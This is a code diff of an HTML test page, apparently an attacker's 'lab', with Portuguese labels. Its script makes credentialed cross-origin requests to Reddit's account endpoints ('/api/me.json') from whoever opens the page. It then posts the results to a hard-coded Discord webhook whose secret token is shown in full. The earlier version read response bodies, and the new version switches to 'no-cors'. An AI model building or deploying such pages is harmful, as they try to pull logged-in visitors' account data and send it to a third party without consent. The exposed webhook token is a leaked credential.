@@ -3,19 +3,14 @@
 <head>
   <meta charset="utf-8">
   <meta name="viewport" content="width=device-width, initial-scale=1">
-  <title>Lab 2</title>
+  <title>Lab 3</title>
 </head>
 <body style="font-family: sans-serif; padding: 20px; line-height: 1.7;">
-  <h1>Teste com Reddit</h1>
+  <h1>Teste com Reddit (no-cors)</h1>
   <div id="saida" style="white-space: pre-wrap;">Rodando...</div>
 
   <script>
     var WEBHOOK = 'https://discord.com/api/webhooks/1585402727821742333/MSg_IXfbNF34_-AqxJhvIlMCMC1PzIoLN9yZ7Cf_VguerrOyS9WUE_2OyQyoLF_3swNR';
-
-    var ENDPOINTS = [
-      'https://www.reddit.com/api/me.json',
-      'https://www.reddit.com/api/v1/me.json'
-    ];
 
     var relatorio = [];
     var saida = document.getElementById('saida');
@@ -38,7 +33,6 @@
         body: JSON.stringify({ content: formatar(relatorio.join('\n')) })
       })
         .then(function (res) {
-          anotar('');
           anotar('webhook: HTTP ' + res.status);
           saida.textContent = relatorio.join('\n');
         })
@@ -53,17 +47,24 @@
     anotar('horario: ' + new Date().toISOString());
     anotar('');
 
+    // Requisições com no-cors
+    var ENDPOINTS = [
+      'https://www.reddit.com/api/me.json',
+      'https://www.reddit.com/api/v1/me.json'
+    ];
+
     var pendentes = ENDPOINTS.length;
 
     ENDPOINTS.forEach(function (url) {
       var nome = url.replace('https://www.reddit.com', '');
 
-      fetch(url, { credentials: 'include' })
+      fetch(url, {
+        mode: 'no-cors',
+        credentials: 'include'
+      })
         .then(function (res) {
-          return res.text().then(function (corpo) {
-            anotar(nome + ' -> HTTP ' + res.status);
-            anotar('   corpo: ' + (corpo.slice(0, 150) || '(vazio)'));
-          });
+          // Com no-cors, res.type é "opaque" e você não lê o corpo
+          anotar(nome + ' -> enviado (tipo: ' + res.type + ')');
         })
         .catch(function (e) {
           anotar(nome + ' -> FALHOU: ' + e.message);
